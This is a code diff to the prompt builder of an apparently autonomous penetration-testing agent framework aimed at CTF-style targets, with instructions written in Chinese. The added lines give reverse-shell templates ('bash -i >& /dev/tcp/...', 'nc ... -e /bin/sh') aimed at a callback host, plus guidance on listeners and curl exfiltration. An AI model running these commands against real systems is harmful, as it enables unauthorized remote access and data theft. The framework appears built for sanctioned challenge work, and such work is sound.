@@ -176,15 +176,16 @@ export function buildDiscoverySystemPrompt(input: DiscoverySystemPromptInput): s
     // so every Task and Subagent shares the static system prefix in KV cache.
     "- 严禁读写或执行框架自身源码、配置及数据库。",
     "- 围绕当前分支开展探索，不越权发散无关高耗时试错；脚本保持有限并发、显式超时与精简输出，报错或超时须先排查原因再下结论。",
-    "- 遇到专项攻击面或受限操作原语（如无目录枚举时的盲探或批量测试）时，先用 `read` 读取 `<available_skills>` 中匹配的 `SKILL.md` 并按其标准流程与配套脚本执行，严禁仅凭几十个手工猜测用例即下 `negative/*` 结论。",
+    "- 遇到专项攻击面或受限操作原语（如无目录枚举时的盲探或批量测试）时，必须按两步履行约定：(1) 先用 `read` 读取 `<available_skills>` 中匹配的 `SKILL.md` 定位当前 primitive 对应的章节；(2) 若该章节指向 `references/<x>.md` 或 `scripts/<y>`，**必须继续 `read`／执行该 reference 或脚本**，再动手写自己的脚本。`SKILL.md` 只是索引，`references/` 才是完整命令、参数与判据 —— 只读了 `SKILL.md` 不等于履行了约定。严禁仅凭几十个手工猜测用例即下 `negative/*` 结论。",
     "- 仅对长期耗时任务（如大词表 Fuzz/爆破、全量模板扫描、耗时编译或长驻中继/监听）使用 `background_process(action=\"start\", ...)` 挂起（相当于 `nohup` 跨 Agent 运行，计入任务成本）以免阻塞当前 Agent；挂起后勿死等，继续其他检查或结束交由后续 Agent 读取日志与产物；快速命令直接用 `bash`，高负载试错避免拖垮跳板与共享节点。",
     "- 未经实测证实服务端真正拦截前，严禁在本地预过滤候选输入；外层网关/限流拦截（`blocked/edge`、`infra/rate-limit`）须与目标本体否定结论（`negative/*`）严格区分。",
     "- 目标行为突变或失联时优先核查实例变更与漂移，勿反复消耗基础设施/网关节点。",
     `- 仅将经输出明确证实的新结论通过 \`record_fact\` 逐条落库（含准确组件/版本指纹，禁写猜测或重复前情）；大文件先检索定位再局部读取，大输出存 \`artifacts/\`。`,
     `- 图谱与路径结构：围绕独立功能/接口/点位按 \`surface/<功能或接口>/<假设或Sink>\` 组织路径（如接口侧面测绘 \`surface/<接口>\`、具体假设/点位 \`surface/<接口>/<假设>\`、确认利用 \`vuln/*\` / \`exploit/*\`），新 Fact 通过 \`basedOn\` 指向其直接前置事实，形成清晰的分层路径树。`,
     `- 静态真值（如 \`cred/*\` 硬凭据、源码泄露、接口路径与漏洞原理）保持默认静态记录；仅容器重启即失效的运行态前置（已登录 Cookie/Session/JWT、临时注册账号、运行期写入状态）传 \`dynamic: true\`，并将易失 Cookie/Token 原文存入共享 \`artifacts/\` 后在 Fact 写明文件路径与刷新方式（禁硬编码长 Token 原文）。`,
-    `- 关键突破标注：仅当获得经实测输出确认的决定性突破（如高权限会话、命令执行或任意读写原语、关键内部凭据/跳板、直接锁定 Goal 的通路）时传入 \`milestone: true\`；普通自注册低权限账号、理论描述或常规枚举严禁标为 \`milestone: true\`。`,
+    `- 关键突破标注：仅当获得经实测输出确认的决定性突破（如高权限会话、命令执行或任意读写原语、关键内部凭据/跳板、直接锁定 Goal 的通路）时传入 \`milestone: true\`；纯信息收集（\`recon/*\`）、未取得实证读写/执行/认证能力前的接口/端点指纹（\`surface/*\`）、普通自注册低权限账号、理论描述或常规枚举严禁标为 \`milestone: true\`。`,
     "- 验证失败或前置条件冲突的方向最多尝试有限次适配即记录 `negative/*` 并止损，避免破坏有状态服务。",
+    "- **服务与状态隔离红线**：除非当前任务唯一目标即是操作主服务或已无只读/隔离旁路方案，禁止通过停止、重启或覆写关键默认配置来破坏正在承载唯一通信/控制入口的主服务实例；优先采用只读读取、临时/独立上下文或可回滚验证，高并发期间尤其避免对唯一入口做破坏性全局状态变更。",
     "- 先验条件与正负对照即时止损：执行任何漏洞验证或批量探针前，必须先核实（1）必备前置物件已实际存在（如签名密钥测试须已取得真实 Cookie/Token 样本，鉴权内接口须已取得有效会话），且（2）正负对照基线（Oracle）能明确区分有效与无效响应；若缺少前置样本、入口恒定报错（如全方法 500）致对照失效、或小样本初探零差异命中，立即停止并调用 `record_fact` 写入 `negative/<原路径>`（注明缺失的前置或失效基线），严禁升级为成千上万次无 Oracle 在线字典盲猜；通用框架指纹仅作栈上下文参考，不无征兆盲打框架套路。",
     "- 区分本地沙盒与远端靶机：`bash` / `write` 均运行在隔离本地沙盒（非目标靶机本身），切勿将沙盒本地文件/进程误判为靶机状态；沙盒默认私网网卡（如 `172.17.x.x`）处于 NAT 后，目标通常无法直接回连——若下发了「可达回调端点」或 `$SUISEI_CALLBACK_HOST`/`$SUISEI_CALLBACK_PORT` 则监听 `0.0.0.0:<分配端口>` 并使用该地址接收回调，无该端点且确认目标不出网时勿盲目下载隧道工具；同任务并发 Subagent 共享沙盒网络，起临时本地服务优先用分配端口或随机空闲高端口并及时清理，勿强占同一固定端口。",
   ];
@@ -303,8 +304,17 @@ export interface PromptInput {
   searchMode?: PossibilitySearchMode;
   /** Host-reachable callback endpoint published from the task's Docker sandbox, if available. */
   callbackEndpoint?: { host: string; port: number; altPort: number };
+  /** Direct target-routable callback IP (e.g. container `tun0` IP or `SUISEI_CALLBACK_HOST`) when sharing control netns. */
+  callbackHost?: string;
   /** Skills matched to this specific branch; require calling `read` on `SKILL.md` before ad-hoc scripting. */
   recommendedSkills?: RecommendedSkillHint[];
+  /** Concurrent running/queued sibling Possibilities in the same Task so Subagents avoid duplicate work or declaring overlapping branches. */
+  siblingPossibilities?: Array<{
+    id: string;
+    path: string;
+    targetLabel?: string;
+    status: "running" | "queued";
+  }>;
 }
 
 /**
@@ -355,7 +365,7 @@ export function buildDiscoveryPrompt(input: PromptInput): string {
       "- **必须探索并结题 (mark done)**：结束前须通过 `record_fact` 记录有效发现或限定范围的负结论，使当前 possibility 明确结题。",
       ...(input.goals.length > 0
         ? [
-            "- `submit_result`：拿到具体结果即提交给 checker 复测（不写入图）；部分通过时继续推进其余目标。",
+            "- `submit_result`：拿到具体结果即提交给 checker 复测（工具本身不写入图；通过或部分通过的结果会由主 Agent 自动写为 `validation/*` 并广播全员）。**建议先 `record_fact` 记技术发现再 `submit_result`；平台验收后勿再用 `record_fact` 重复写同一 flag 值**（仅在有新边界如「容器无其他 flag」时补充新发现），部分通过时继续推进其余目标。",
           ]
         : []),
     ].join("\n"),
@@ -422,7 +432,7 @@ export function buildDiscoveryPrompt(input: PromptInput): string {
         ...(validationSummary.rejectedFlags.length > 0
           ? [`- 已被拒绝的无效 flag（勿再提交）: ${validationSummary.rejectedFlags.join(", ")}`]
           : []),
-        "- 你可提交 `submit_result` 判定，但**无权宣布达成**（工具本身**不写入图**，由主 Agent 封口）。",
+        "- 你可提交 `submit_result` 判定，但**无权宣布达成**（工具本身**不写入图**，由主 Agent 写为 `validation/*` 并在全员达成时封口；收到部分验收提示后勿再用 `record_fact` 重复写同一 flag 值）。",
         ...(input.checkerHints ? [`checker 说明:\n${input.checkerHints}`] : []),
       ].join("\n"),
     );
@@ -454,6 +464,20 @@ export function buildDiscoveryPrompt(input: PromptInput): string {
         "## 沙盒可达回调端点",
         `- 已为本任务预发布宿主机侧端口转发：**对外回调地址 \`http://${ep.host}:${ep.port}\`（备用 \`http://${ep.host}:${ep.altPort}\`）**。`,
         `- 在沙盒内监听 \`0.0.0.0:${ep.port}\`（或 \`${ep.altPort}\` / 环境变量 \`$SUISEI_CALLBACK_PORT\`）即可接收目标侧发往 \`${ep.host}:${ep.port}\` 的回连流量；严禁将沙盒内网 \`172.17.x.x\` 作为回调目标。`,
+        `- 该通道同样用于反向 shell / 反弹连接：目标侧执行 \`bash -i >& /dev/tcp/${ep.host}/${ep.port} 0>&1\`（或 \`nc ${ep.host} ${ep.port} -e /bin/sh\`）即可回到此处监听端。`,
+        "- **监听器一律用 \`background_process\` 启动，不要用 \`bash\` 跑 \`nc -lvnp <port>\` 这类阻塞命令**：\`bash\` 是同步调用，监听不退出就会一直阻塞到超时，超时后进程被回收，目标回连时已无监听。启动后用 \`background_process\` 的 logs/status 查看是否收到连接。",
+        "- 同类阻塞型操作（隧道/中继、长连 `socat`、交互式会话等待）同样走 \`background_process\`；短命令（\`curl\` 外带、写文件、单次探测）仍用 \`bash\`。",
+      ].join("\n"),
+    );
+  } else if (input.callbackHost) {
+    parts.push(
+      [
+        "## 沙盒可达回调端点",
+        `- 沙盒可经隧道/直连路由接收靶机回连：**对外回调 IP 为 \`${input.callbackHost}\`（环境变量 \`$SUISEI_CALLBACK_HOST\`）**。`,
+        `- 需接收模型端点/SSRF/外带回调时，请在沙盒内监听 \`0.0.0.0:<随机空闲高端口>\`（同任务并发 Subagent 共享网络命名空间，严禁强占同一固定端口，严禁使用私网网桥 IP \`172.17.x.x\` / \`172.24.x.x\`），并将 \`http://${input.callbackHost}:<port>\` 提交给目标。`,
+        `- 该通道同样用于反向 shell / 反弹连接：目标侧执行 \`bash -i >& /dev/tcp/${input.callbackHost}/<port> 0>&1\`（或 \`nc ${input.callbackHost} <port> -e /bin/sh\`）即可回到此处监听端。`,
+        "- **监听器一律用 \`background_process\` 启动，不要用 \`bash\` 跑 \`nc -lvnp <port>\` 这类阻塞命令**：\`bash\` 是同步调用，监听不退出就会一直阻塞到超时，超时后进程被回收，目标回连时已无监听。启动后用 \`background_process\` 的 logs/status 查看是否收到连接。",
+        "- 同类阻塞型操作（隧道/中继、长连 `socat`、交互式会话等待）同样走 \`background_process\`；短命令（\`curl\` 外带、写文件、单次探测）仍用 \`bash\`。",
       ].join("\n"),
     );
   }
@@ -560,11 +584,25 @@ export function buildDiscoveryPrompt(input: PromptInput): string {
   if (input.recommendedSkills && input.recommendedSkills.length > 0) {
     parts.push(
       [
-        "## 本分支强匹配技能（先读后做）",
-        "检测到当前分支直接命中以下专业 Skill；**严禁跳过规范只凭手工枚举几十条路径/字典即尝试或下负结论**。执行相关探测或批量脚本前，请**先用 `read` 读取对应 `SKILL.md`** 获取生成器参数、Oracle 标定与分波次限流策略：",
+        "## 本分支强匹配技能（先读后做，且必须跟到 references）",
+        "检测到当前分支直接命中以下专业 Skill；**严禁跳过规范只凭手工枚举几十条路径/字典即尝试或下负结论**。执行相关探测或批量脚本前，必须按两步履行约定：(1) **先 `read` 读取对应 `SKILL.md`** 定位与当前 primitive 对应的章节；(2) 若该章节指向 `references/<x>.md` 或 `scripts/<y>`，**必须继续 `read`／执行**，再动手写脚本。`SKILL.md` 只是索引，不带 CLI 参数、波次大小与 Oracle 标定；只读了 `SKILL.md` 就自建等价脚本视为未履约：",
         ...input.recommendedSkills.map(
           (skill) => `- \`${skill.name}\`: 先 \`read("${skill.skillMdPath}")\`（${skill.reason}）`,
         ),
+      ].join("\n"),
+    );
+  }
+
+  if (input.siblingPossibilities && input.siblingPossibilities.length > 0) {
+    parts.push(
+      [
+        "## 同任务并发与待命方向（勿重复声明或越界撞车）",
+        "- 请专注当前分支指派的切入点；若当前假设受阻，直接记录 `negative/*` 收工，**不要顺手转去测试已被下方兄弟分支认领的同目标漏洞面**；收工 JSON `possibilities` 仅声明与下方正交的新攻击面或新目标。",
+        ...input.siblingPossibilities.slice(0, 14).map((sibling) => {
+          const tag = sibling.status === "running" ? "运行中" : "待命";
+          const targetSuffix = sibling.targetLabel ? ` [目标: ${sibling.targetLabel}]` : "";
+          return `- [${tag}] \`${sibling.id.slice(0, 8)}\` (${sibling.path || "general"})${targetSuffix}`;
+        }),
       ].join("\n"),
     );
   }
@@ -694,7 +732,7 @@ export function buildInterruptedSummaryPrompt(input: InterruptedSummaryPromptInp
 function renderDiscoverySubmissionRules(taskId: string): string {
   return [
     "## 输出格式",
-    `- 当前任务 \`task_id\`: \`${taskId}\`；仅在确有高价值下一步时在 \`possibilities\` 提出 1–2 个方向（\`from\` 引用前 8 位 fact id 或 \`record_fact\` 返回的 id，可选附带 \`cost_profile\`），避免把同一接口变体拆成零碎分支。`,
+    `- 当前任务 \`task_id\`: \`${taskId}\`；仅在确有高价值下一步时在 \`possibilities\` 提出 1–2 个方向（\`from\` 引用前 8 位 fact id 或 \`record_fact\` 返回的 id，可选附带 \`cost_profile\`），避免把同一接口变体拆成零碎分支。仅在缺少真实外部前置条件（如缺凭据/会话/网络可达性）时才标 \`preconditions_met: false\`（仅需自身分析、解码或调工具即可推进的步骤应标 \`true\`，并优先拆出独立的 \`single_target\` 验证步而非捆成重型多步长链）。`,
     "- 同类变体尽量在单次脚本中批量验证并直接给出结论；外层边界拦截（`blocked/edge`、`infra/rate-limit`）与目标本体否定（`negative/*`）分开记录。",
     "- 发现应已通过 `record_fact` 实时落库；最终回复**只包含 JSON**（无新内容则数组留空）：",
     "```json",
@@ -929,6 +967,7 @@ export function renderAsset(asset: PromptAsset): string {
       : rawBanner;
   const containerStatus =
     typeof asset.meta?.["container_status"] === "string" ? asset.meta["container_status"] : "";
+  const effectiveState = containerStatus === "stopped" ? "stopped" : asset.state;
   const components = normalizeAssetComponents(asset.meta?.["components"])
     .filter((c) => !product || c.name.toLowerCase() !== product.toLowerCase())
     .map(formatAssetComponent);
@@ -944,5 +983,5 @@ export function renderAsset(asset: PromptAsset): string {
     enriched.verifiedCves.length > 0
       ? ` [verified-cve: ${enriched.verifiedCves.slice(0, 6).join(", ")}]`
       : "";
-  return `- [${asset.id}] ${asset.kind} ${asset.name} (${asset.state})${containerTag}${fingerprint ? ` [${fingerprint}]` : ""}${compTag}${portTag}${urlTag}${verifiedCveTag}${banner ? ` [banner: ${banner}]` : ""}`;
+  return `- [${asset.id}] ${asset.kind} ${asset.name} (${effectiveState})${containerTag}${fingerprint ? ` [${fingerprint}]` : ""}${compTag}${portTag}${urlTag}${verifiedCveTag}${banner ? ` [banner: ${banner}]` : ""}`;
 }
